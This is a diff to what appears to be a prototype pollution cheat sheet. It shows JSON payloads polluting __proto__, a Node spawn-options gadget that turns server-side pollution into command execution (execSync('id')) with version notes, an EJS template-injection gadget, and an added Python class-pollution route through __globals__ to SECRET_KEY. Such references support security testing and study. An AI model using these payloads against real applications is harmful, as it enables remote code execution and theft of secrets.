@@ -30,9 +30,9 @@ Server-side (JSON):
 {"__proto__":{"evilProp":"val"}}
 {"constructor":{"prototype":{"evilProp":"val"}}}
 ```
-SSPP -> RCE gadget (Node spawn options), lab only:
+SSPP -> RCE gadget (Node spawn options), lab only. Tested: works on Node 14, on 16 only for a call with options (execSync(cmd, {...})), not on 18 or newer:
 ```json
-{"__proto__":{"shell":"node","argv0":"console.log(require('child_process').execSync('id').toString())//","NODE_OPTIONS":"--require /proc/self/environ"}}
+{"__proto__":{"shell":"node","argv0":"console.log(require('child_process').execSync('id').toString())//","NODE_OPTIONS":"--require /proc/self/cmdline"}}
 ```
 EJS gadget: pollute `outputFunctionName`/`escapeFunction` to inject JS into the compiled template (old versions; EJS 3.1.10 refuses it). Lab only.
 
@@ -57,3 +57,7 @@ EJS gadget: pollute `outputFunctionName`/`escapeFunction` to inject JS into the 
 ## References
 - https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Prototype%20Pollution
 - https://portswigger.net/web-security/prototype-pollution
+
+## Also: Python
+- "Class pollution": a merge or a "set a.b.c" on objects, such as pydash.set_ or setattr in a loop: __class__.__init__.__globals__ leads to the module's settings and SECRET_KEY. It changes the running process until it
+  is restarted: lab, or ask. django-unicorn: CVE-2025-24370, 0.62.0.
